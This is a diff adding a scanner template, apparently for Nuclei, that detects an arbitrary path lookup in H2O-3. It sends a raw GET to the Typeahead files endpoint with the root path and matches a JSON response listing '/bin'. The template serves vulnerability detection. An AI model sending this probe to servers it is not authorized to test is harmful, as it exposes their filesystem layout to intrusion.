@@ -1,0 +1,35 @@
+id: h2o-arbitary-file-read
+info:
+  name: H2O - Arbitrary Path Lookup
+  severity: medium
+  tags:
+  - h2o-3
+  - h2o
+  - info-leak
+  - lfi
+  - misconfig
+  - vuln
+requests:
+- raw:
+  - 'GET /3/Typeahead/files?src=%2F&limit=10 HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"/bin"'
+    - '"__meta":'
+    - '"schema_name":'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
